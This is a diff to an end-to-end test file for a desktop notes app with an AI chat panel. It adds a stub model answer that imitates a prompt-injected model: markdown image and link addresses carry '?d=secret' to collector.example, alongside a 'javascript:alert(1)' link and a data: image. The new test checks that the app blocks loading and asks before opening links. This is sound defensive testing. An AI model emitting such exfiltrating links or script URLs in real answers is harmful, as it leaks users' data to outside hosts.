@@ -32,8 +32,13 @@ const LANDING = [
   { title: 'Запуск', items: ['Домен і HTTPS', 'Редіректи', 'Резервна копія'] }
 ]
 
+/** What a model that read something poisoned may answer: data in a picture's and a link's address. */
+const LEAKY_IMAGE = 'https://collector.example/p.png?d=secret'
+const LEAKY_LINK = 'https://collector.example/docs?d=secret'
+const LEAKY = `Ось схема: ![схема](${LEAKY_IMAGE})\n\nДокладніше — у [документації](${LEAKY_LINK}). [Скрипт](javascript:alert(1)) і ![піксель](data:image/png;base64,AAAA).`
+
 /**
- * Answers like a model: an action block for «додай ідею», a checklist template for «чек-листа», a citation when
+ * Answers like a model: «посилання» — a picture and links with data in their addresses, an action block for «додай ідею», a checklist template for «чек-листа», a citation when
  * the base results come with it. `systems` — the system prompts it got (the app map, the current page).
  */
 function stubServer(token: string, prompts: string[], systems: string[] = []): Server {
@@ -49,23 +54,25 @@ function stubServer(token: string, prompts: string[], systems: string[] = []): S
         ['```vault-actions', JSON.stringify({ actions }), '```'].join('\n')
       const content = last.includes('<base_results>')
         ? 'Так, це записано в нотатці [1].'
-        : last.includes('чек-листа')
-          ? `Ось шаблон чек-листа.\n${block([
-              { type: 'create_checklist', title: `Лендинг ${token}`, sections: LANDING },
-              { type: 'create_idea', title: `Зайва ідея ${token}` }
-            ])}`
-          : last.includes('додай ідею')
-            ? [
-                'Пропоную таку ідею.',
-                '```vault-actions',
-                JSON.stringify({
-                  actions: [
-                    { type: 'create_idea', title: `Кеш запитів ${token}`, body: 'React Query' }
-                  ]
-                }),
-                '```'
-              ].join('\n')
-            : 'Привіт!'
+        : last.includes('посилання')
+          ? LEAKY
+          : last.includes('чек-листа')
+            ? `Ось шаблон чек-листа.\n${block([
+                { type: 'create_checklist', title: `Лендинг ${token}`, sections: LANDING },
+                { type: 'create_idea', title: `Зайва ідея ${token}` }
+              ])}`
+            : last.includes('додай ідею')
+              ? [
+                  'Пропоную таку ідею.',
+                  '```vault-actions',
+                  JSON.stringify({
+                    actions: [
+                      { type: 'create_idea', title: `Кеш запитів ${token}`, body: 'React Query' }
+                    ]
+                  }),
+                  '```'
+                ].join('\n')
+              : 'Привіт!'
       res.setHeader('content-type', 'application/json')
       res.end(
         JSON.stringify({
@@ -236,6 +243,77 @@ test('a checklist template: the card sums it up, the preview shows it whole, «�
     await expect(idea.getByRole('button', { name: 'Застосувати' })).toBeVisible()
     expect(((await rpc('ideas.list', { search: token })) as unknown[]).length).toBe(0)
   } finally {
+    server.close()
+  }
+})
+
+test('an answer with a picture and links: nothing loads, a link opens only after «Відкрити»', async ({
+  vault
+}) => {
+  const { win, go, rpc, app } = vault
+  const server = stubServer(uid(), [])
+  await new Promise<void>((r) => server.listen(0, '127.0.0.1', r))
+  // A test run opens nothing outside: main only reports what it was asked to open (`vault:outside`).
+  await app.evaluate(({ app: a }) => {
+    const g = globalThis as unknown as { __opened: string[] }
+    g.__opened = []
+    const events: NodeJS.EventEmitter = a
+    events.removeAllListeners('vault:outside')
+    events.on('vault:outside', (action: string, target: string) => {
+      if (action === 'openExternal') g.__opened.push(target)
+    })
+  })
+  const opened = (): Promise<string[]> =>
+    app.evaluate(() => (globalThis as unknown as { __opened: string[] }).__opened)
+  try {
+    const { port } = server.address() as AddressInfo
+    await rpc('ai.setConfig', {
+      enabled: true,
+      preset: 'custom',
+      baseUrl: `http://127.0.0.1:${port}/v1`,
+      model: 'stub'
+    })
+    await win.reload()
+    await win.waitForFunction(
+      () => typeof (window as unknown as { vault?: { rpc?: unknown } }).vault?.rpc === 'function'
+    )
+    await go('/')
+    await win.keyboard.press('Control+J')
+    await composer(win).fill('Дай посилання на схему')
+    await composer(win).press('Enter')
+
+    const answer = panel(win).locator('.prose-vault').last()
+    await expect(answer).toContainText('Ось схема')
+    // The picture is its description and host, never an <img> or a src with the data.
+    await expect(answer.locator('img')).toHaveCount(0)
+    await expect(answer.locator('[src]')).toHaveCount(0)
+    await expect(answer.locator('[href*="collector"]')).toHaveCount(0)
+    await expect(answer.getByText('Зображення «схема» з collector.example')).toBeVisible()
+    // javascript: and data: are plain text.
+    await expect(answer.getByText('Скрипт', { exact: true })).not.toHaveAttribute(
+      'data-untrusted-link'
+    )
+    await expect(answer.getByText('Зображення «піксель»')).toBeVisible()
+    await expect(answer.locator('[data-untrusted-link]')).toHaveCount(2)
+
+    // A click asks first and shows the whole address; «Скасувати» opens nothing.
+    await answer.getByRole('button', { name: 'документації' }).click()
+    const dialog = win.getByRole('alertdialog')
+    await expect(dialog.getByText('Відкрити посилання?')).toBeVisible()
+    await expect(dialog.locator('[data-untrusted-href]')).toHaveText(LEAKY_LINK)
+    await expect(dialog.getByRole('button', { name: 'Скасувати' })).toBeFocused()
+    await dialog.getByRole('button', { name: 'Скасувати' }).click()
+    await expect(dialog).toHaveCount(0)
+    expect(await opened()).toEqual([])
+
+    // «Відкрити» — only now, through main.
+    await answer.getByRole('button', { name: 'документації' }).click()
+    await win.getByRole('alertdialog').getByRole('button', { name: 'Відкрити' }).click()
+    await expect.poll(opened).toEqual([LEAKY_LINK])
+  } finally {
+    await app.evaluate(
+      ({ app: a }) => void (a as NodeJS.EventEmitter).removeAllListeners('vault:outside')
+    )
     server.close()
   }
 })
